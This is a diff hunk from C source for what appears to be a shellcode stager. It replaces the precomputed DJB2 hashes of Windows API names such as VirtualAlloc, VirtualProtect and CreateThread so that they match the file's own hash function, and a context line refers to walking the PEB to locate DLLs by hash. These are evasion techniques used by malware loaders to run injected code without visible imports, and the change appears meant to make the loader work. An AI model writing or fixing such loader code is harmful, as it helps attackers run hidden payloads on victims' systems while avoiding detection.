@@ -50,17 +50,17 @@ static unsigned long stager_hash(const char* str) {
     return hash;
 }
 
-/* Hash constants (precomputed DJB2) */
-#define H_KERNEL32          0x6A4ABC5B
-#define H_LOADLIBRARYA      0xEC0E4E8E
-#define H_GETPROCADDRESS    0x7C0DFCAA
-#define H_VIRTUALALLOC      0x91AFCA54
-#define H_VIRTUALFREE       0x030633AC
-#define H_VIRTUALPROTECT    0x10066F2F
-#define H_CREATETHREAD      0x544E6038
-#define H_WAITFORSINGLEOBJ  0xDF1B3DA7
-#define H_SLEEP             0xDB2B49E0
-#define H_EXITTHREAD        0x2D3FCD70
+/* Hash constants (precomputed DJB2, matching stager_hash()) */
+#define H_KERNEL32          0x7040EE75
+#define H_LOADLIBRARYA      0x5FBFF0FB
+#define H_GETPROCADDRESS    0xCF31BB1F
+#define H_VIRTUALALLOC      0x382C0F97
+#define H_VIRTUALFREE       0x668FCF2E
+#define H_VIRTUALPROTECT    0x844FF18D
+#define H_CREATETHREAD      0x7F08F451
+#define H_WAITFORSINGLEOBJ  0xECCDA1BA
+#define H_SLEEP             0x0E19E5FE
+#define H_EXITTHREAD        0x7ACB5457
 
 /**
  * Walk the PEB to find a loaded DLL by DJB2 hash of its name.
